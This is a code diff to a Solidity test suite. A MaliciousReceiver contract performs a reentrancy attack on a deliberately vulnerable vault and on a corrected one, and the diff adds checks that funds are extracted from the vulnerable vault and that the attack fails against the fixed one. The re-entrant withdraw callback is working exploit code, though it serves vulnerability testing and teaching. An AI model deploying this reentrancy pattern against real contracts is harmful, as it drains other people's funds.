@@ -11,6 +11,12 @@ import "./CorrectedVault.sol";
 contract MaliciousReceiver {
     address public target;
     uint256 public attackCount;
+    uint256 public initialAttackerBalance;
+    uint256 public finalAttackerBalance;
+    uint256 public initialVaultBalance;
+    uint256 public finalVaultBalance;
+    bool public reentrancyAttempted;
+    bool public reentrancySucceeded;
     bool public isVulnerableTarget;
 
     constructor(address _target, bool _isVulnerableTarget) {
@@ -19,6 +25,9 @@ contract MaliciousReceiver {
     }
 
     function executeAttack() external payable {
+        require(msg.value > 0, "Zero deposit");
+        initialAttackerBalance = address(this).balance - msg.value;
+        initialVaultBalance = address(target).balance;
         if (isVulnerableTarget) {
             VulnerableVault(target).deposit{value: msg.value}();
             VulnerableVault(target).withdraw(msg.value);
@@ -26,17 +35,22 @@ contract MaliciousReceiver {
             CorrectedVault(target).deposit{value: msg.value}();
             CorrectedVault(target).withdraw(msg.value);
         }
+        finalAttackerBalance = address(this).balance;
+        finalVaultBalance = address(target).balance;
     }
 
     receive() external payable {
         // Re-enter once if target contract balance allows
         if (attackCount < 1 && address(target).balance >= msg.value) {
             attackCount++;
+            reentrancyAttempted = true;
+            bool success;
             if (isVulnerableTarget) {
-                VulnerableVault(target).withdraw(msg.value);
+                (success, ) = address(target).call(abi.encodeWithSignature("withdraw(uint256)", msg.value));
             } else {
-                CorrectedVault(target).withdraw(msg.value);
+                (success, ) = address(target).call(abi.encodeWithSignature("withdraw(uint256)", msg.value));
             }
+            reentrancySucceeded = success;
         }
     }
 }
@@ -78,8 +92,10 @@ contract ReentrancyExploitTest {
     function test_reentrancy_succeeds_on_vulnerable_vault() public {
         vm.deal(address(vulnAttacker), 1 ether);
         vulnAttacker.executeAttack{value: 1 ether}();
-        // Attacker deposited 1 ETH but extracted 2 ETH via reentrancy
-        require(address(vulnAttacker).balance >= 2 ether, "Attack failed to drain funds");
+        require(vulnAttacker.reentrancyAttempted(), "Reentrant callback did not execute");
+        require(vulnAttacker.reentrancySucceeded(), "Nested withdrawal failed");
+        require(vulnAttacker.finalAttackerBalance() > vulnAttacker.initialAttackerBalance() + 1 ether, "Unauthorized extraction not demonstrated");
+        require(vulnAttacker.finalVaultBalance() < vulnAttacker.initialVaultBalance(), "Vault balance did not decrease");
     }
 
     // Criterion 2: Attack fails against corrected contract
